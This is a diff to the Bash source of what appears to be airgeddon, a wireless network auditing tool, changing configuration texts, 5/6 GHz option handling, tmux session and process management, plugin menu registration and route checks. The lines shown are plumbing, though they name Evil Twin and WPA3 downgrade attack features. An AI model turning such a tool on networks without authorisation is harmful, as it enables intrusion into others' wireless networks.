+	boolean_options_env_vars["${ordered_options_env_vars[12]},rcfile_text"]="#Enabled true / Disabled false - Enable plugins system - Default value ${boolean_options_env_vars[${ordered_options_env_vars[12]},'default_value']}"
+	boolean_options_env_vars["${ordered_options_env_vars[13]},rcfile_text"]="#Enabled true / Disabled false - Enable ESSID stripping during Evil Twin attacks - Default value ${boolean_options_env_vars[${ordered_options_env_vars[13]},'default_value']}"
+	boolean_options_env_vars["${ordered_options_env_vars[14]},rcfile_text"]="#Enabled true / Disabled false - Enable sounds for Evil Twin attacks - Default value ${boolean_options_env_vars[${ordered_options_env_vars[14]},'default_value']}"
+	boolean_options_env_vars["${ordered_options_env_vars[15]},rcfile_text"]="#Enabled true / Disabled false - Development mode for faster development skipping intro and all initial checks - Default value ${boolean_options_env_vars[${ordered_options_env_vars[15]},'default_value']}"
+	boolean_options_env_vars["${ordered_options_env_vars[16]},rcfile_text"]="#Enabled true / Disabled false - Debug mode for development printing debug information - Default value ${boolean_options_env_vars[${ordered_options_env_vars[16]},'default_value']}"
 
 	readarray -t ENV_VARS_ELEMENTS < <(printf %s\\n "${!nonboolean_options_env_vars[@]} ${!boolean_options_env_vars[@]}" | cut -d, -f1 | sort -u)
 	readarray -t ENV_BOOLEAN_VARS_ELEMENTS < <(printf %s\\n "${!boolean_options_env_vars[@]}" | cut -d, -f1 | sort -u)
@@ -18842,6 +20835,8 @@ function env_vars_values_validation() {
 	debug_print
 
 	declare -gA errors_on_configuration_vars
+	forced_6ghz_disabled_by_5ghz=0
+	forced_5ghz_enabled_by_6ghz=0
 
 	for item in "${ARRAY_ENV_VARS_ELEMENTS[@]}"; do
 		if [ -z "${!item}" ]; then
@@ -18879,6 +20874,19 @@ function env_vars_values_validation() {
 			fi
 		fi
 	done
+
+	if ! "${AIRGEDDON_5GHZ_ENABLED:-false}" && "${AIRGEDDON_6GHZ_ENABLED:-false}"; then
+		forced_6ghz_disabled_by_5ghz=1
+		sed -ri "s:(AIRGEDDON_6GHZ_ENABLED)=(true):\1=false:" "${rc_path}" 2> /dev/null
+		eval "export AIRGEDDON_6GHZ_ENABLED=false"
+	fi
+
+	if "${AIRGEDDON_6GHZ_ENABLED:-false}" && ! "${AIRGEDDON_5GHZ_ENABLED:-false}"; then
+		forced_5ghz_enabled_by_6ghz=1
+		sed -ri "s:(AIRGEDDON_5GHZ_ENABLED)=(false):\1=true:" "${rc_path}" 2> /dev/null
+		eval "export AIRGEDDON_5GHZ_ENABLED=true"
+	fi
+
 }
 
 #Print possible issues on configuration vars
@@ -18909,6 +20917,17 @@ function print_configuration_vars_issues() {
 			fi
 		fi
 	done
+
+	if [ "${forced_6ghz_disabled_by_5ghz}" -eq 1 ]; then
+		echo
+		language_strings "${language}" 827 "yellow"
+		stop_on_var_errors=1
+	fi
+	if [ "${forced_5ghz_enabled_by_6ghz}" -eq 1 ]; then
+		echo
+		language_strings "${language}" 830 "yellow"
+		stop_on_var_errors=1
+	fi
 
 	if [ "${stop_on_var_errors}" -eq 1 ]; then
 		echo
@@ -18951,6 +20970,19 @@ function docker_detection() {
 
 	if [ -f /.dockerenv ]; then
 		is_docker=1
+	fi
+}
+
+#Set sounds for evil twin attacks if set
+function initialize_sounds() {
+
+	debug_print
+
+	able_to_play_sounds=0
+	if "${AIRGEDDON_EVIL_TWIN_SOUNDS:-true}"; then
+		if hash play 2> /dev/null; then
+			able_to_play_sounds=1
+		fi
 	fi
 }
 
@@ -19051,6 +21083,7 @@ function initialize_tmux() {
 function start_airgeddon_from_tmux() {
 
 	debug_print
+	local tmux_handoff_rc
 
 	tmux rename-window -t "${session_name}" "${tmux_main_window}"
 	tmux send-keys -t "${session_name}:${tmux_main_window}" "clear;cd ${scriptfolder};bash ${scriptname} \"true\" \"${airgeddon_uid}\"" ENTER
@@ -19059,6 +21092,11 @@ function start_airgeddon_from_tmux() {
 		tmux attach -t "${session_name}"
 	else
 		tmux switch-client -t "${session_name}"
+	fi
+	tmux_handoff_rc=$?
+	if [ "${tmux_handoff_rc}" -ne 0 ]; then
+		tmux kill-session -t "${session_name}" > /dev/null 2>&1
+		return "${tmux_handoff_rc}"
 	fi
 }
 
@@ -19071,9 +21109,11 @@ function create_tmux_session() {
 
 	if [ "${2}" = "true" ]; then
 		tmux new-session -d -s "${1}"
+		tmux set-option -t "${1}" mouse on
 		start_airgeddon_from_tmux "normal"
 	else
 		tmux new-session -d -s "${1}"
+		tmux set-option -t "${1}" mouse on
 		start_airgeddon_from_tmux "nested"
 	fi
 }
@@ -19157,7 +21197,7 @@ function kill_tmux_windows() {
 				continue
 			fi
 		fi
-		tmux kill-window -t "${session_name}:${current_window_name}"
+		tmux kill-window -t "${session_name}:${current_window_name}" 2> /dev/null
 	done
 }
 
@@ -19167,27 +21207,46 @@ function wait_for_process() {
 
 	debug_print
 
-	local running_process
 	local running_process_pid
 	local running_process_cmd_line
+	local trapped_signal
+	local process_aborted=0
 	running_process_cmd_line=$(echo "${1}" | tr -d '"')
 
 	while [ -z "${running_process_pid}" ]; do
-		running_process_pid=$(ps --no-headers aux | grep "${running_process_cmd_line}" | grep -v "grep ${running_process_cmd_line}" | awk '{print $2}' | tr '\n' ':')
+		running_process_pid=$(ps --no-headers auxww | grep "${running_process_cmd_line}" | grep -v "grep ${running_process_cmd_line}" | awk '{print $2}' | tr '\n' ':')
 		if [ -n "${running_process_pid}" ]; then
 			running_process_pid="${running_process_pid%%:*}"
-			running_process="${running_process_pid}"
+		else
+			sleep 0.1
 		fi
 	done
 
-	while [ -n "${running_process}" ]; do
-		running_process=$(ps aux | grep "${running_process_pid}" | grep -v "grep ${running_process_pid}")
+	abort_wait_for_process=0
+	trap 'abort_wait_for_process=1' INT SIGTSTP
+
+	while kill -0 "${running_process_pid}" 2> /dev/null; do
+		if [ "${abort_wait_for_process}" -eq 1 ]; then
+			process_aborted=1
+			kill "${running_process_pid}" &> /dev/null
+			break
+		fi
 		sleep 0.2
+	done
+
+	for trapped_signal in SIGINT SIGHUP INT SIGTSTP; do
+		trap "capture_traps ${trapped_signal}" "${trapped_signal}"
 	done
 
 	if [ "${AIRGEDDON_WINDOWS_HANDLING}" = "tmux" ]; then
 		tmux kill-window -t "${session_name}:${2}"
 	fi
+
+	if [ "${process_aborted}" -eq 1 ]; then
+		return 1
+	fi
+
+	return 0
 }
 
 #Function to capture PID of a process started inside tmux and setting it to a global variable
@@ -19203,7 +21262,8 @@ function get_tmux_process_id() {
 
 		process_cmd_line=$(echo "${1}" | tr -d '"')
 		while [ -z "${process_pid}" ]; do
-			process_pid=$(ps --no-headers aux | grep "${process_cmd_line}" | grep -v "grep ${process_cmd_line}" | awk '{print $2}')
+			process_pid=$(ps --no-headers aux | grep "${process_cmd_line}" | grep -v "grep ${process_cmd_line}" | awk '{print $2}' | head -n 1)
+			[ -z "${process_pid}" ] && sleep 0.1
 		done
 		global_process_pid="${process_pid}"
 	fi
@@ -19262,6 +21322,8 @@ function parse_plugins() {
 
 					if grep -q -E "^plugin_enabled=1$" "${file}"; then
 
+						unset plugin_wpa3_menu_option_function plugin_wpa3_menu_option_language_string
+
 						#shellcheck source=./plugins/missing_dependencies.sh
 						source "${file}" "$@"
 
@@ -19269,6 +21331,9 @@ function parse_plugins() {
 						plugin_validation_result=$?
 						if [ "${plugin_validation_result}" -eq 0 ]; then
 							plugins_enabled+=("${plugin_short_name}")
+							if [ -n "${plugin_wpa3_menu_option_function}" ] && [ -n "${plugin_wpa3_menu_option_language_string}" ]; then
+								register_wpa3_plugin_menu_option "${plugin_wpa3_menu_option_function}" "${plugin_wpa3_menu_option_language_string}"
+							fi
 						fi
 					fi
 				fi
@@ -19657,8 +21722,19 @@ function check_default_route() {
 
 	debug_print
 
-	(set -o pipefail && ip route | awk '/^default/{print $5}' | grep "${1}" > /dev/null)
-	return $?
+	local target_ip=""
+
+	for item in "${ips_to_check_internet[@]}"; do
+		if [ -n "${item}" ]; then
+			target_ip="${item}"
+
+			if (set -o pipefail && ip -4 route get "${target_ip}" 2> /dev/null | awk '{for(i=1;i<=NF;i++){if($i=="dev"){print $(i+1); exit}}}' | grep -Fx "${1}" > /dev/null); then
+				return 0
+			fi
+		fi
+	done
+
+	return 1
 }
 
 #Update the script if your version is outdated
@@ -19771,6 +21847,7 @@ function remove_warnings() {
 	echo "${enterprise_certificates_dependencies[@]}" > /dev/null 2>&1
 	echo "${pmkid_dependencies[@]}" > /dev/null 2>&1
 	echo "${wpa3_downgrade_attack_dependencies[@]}" > /dev/null 2>&1
+	echo "${wpa3_mfp_analysis_dependencies[@]}" > /dev/null 2>&1
 	echo "${is_arm}" > /dev/null 2>&1
 }
 
@@ -19787,7 +21864,7 @@ function print_large_separator() {
 
 	debug_print
 
-	echo_blue "-------------------------------------------------------"
+	echo_blue "----------------------------------------------------------------"
 }
 
 #Add the PoT prefix on printed strings if PoT mark is found
@@ -19967,6 +22044,7 @@ function main() {
 	if [ "${AIRGEDDON_WINDOWS_HANDLING}" = "xterm" ]; then
 		check_graphics_system
 		detect_screen_resolution
+		detect_xterm_layout
 	fi
 
 	set_possible_aliases
@@ -20002,30 +22080,45 @@ function main() {
 		check_wsl
 
 		if [ "${AIRGEDDON_WINDOWS_HANDLING}" = "xterm" ]; then
-			echo
-			if [[ "${resolution_detected}" -eq 1 ]] && [[ "${xterm_ok}" -eq 1 ]]; then
-				language_strings "${language}" 294 "blue"
+			if [ "${xterm_ok}" -eq 0 ]; then
+				echo
+				case "${graphics_system}" in
+					"x11")
+						language_strings "${language}" 476 "red"
+						exit_code=1
+						exit_script_option
+					;;
+					"wayland")
+						language_strings "${language}" 704 "red"
+						exit_code=1
+						exit_script_option
+					;;
+					"tty"|*)
+						language_strings "${language}" 705 "red"
+						exit_code=1
+						exit_script_option
+					;;
+				esac
 			else
-				if [ "${xterm_ok}" -eq 0 ]; then
-					case "${graphics_system}" in
-						"x11")
-							language_strings "${language}" 476 "red"
-							exit_code=1
-							exit_script_option
-						;;
-						"wayland")
-							language_strings "${language}" 704 "red"
-							exit_code=1
-							exit_script_option
-						;;
-						"tty"|*)
-							language_strings "${language}" 705 "red"
-							exit_code=1
-							exit_script_option
-						;;
-					esac
+				echo
+				if [ "${resolution_detected}" -eq 1 ]; then
+					language_strings "${language}" 294 "blue"
 				else
 					language_strings "${language}" 295 "red"
+				fi
+
+				unavailable_xterm_tools=""
+				if [ "${resolution_detected}" -eq 0 ]; then
+					unavailable_xterm_tools="xdpyinfo"
+				fi
+				if [ "${dynamic_xterm_layout}" -eq 0 ]; then
+					if [ -n "${unavailable_xterm_tools}" ]; then
+						unavailable_xterm_tools+=", xprop"
+					else
+						unavailable_xterm_tools="xprop"
+					fi
+				fi
+				if [ -n "${unavailable_xterm_tools}" ]; then
 					echo
 					language_strings "${language}" 300 "yellow"
 				fi
@@ -20055,7 +22148,9 @@ function main() {
 
 	print_configuration_vars_issues
 	initialize_extended_colorized_output
+	initialize_sounds
 	set_windows_sizes
+	channel_mappings
 	select_interface
 	initialize_menu_options_dependencies
 	remove_warnings
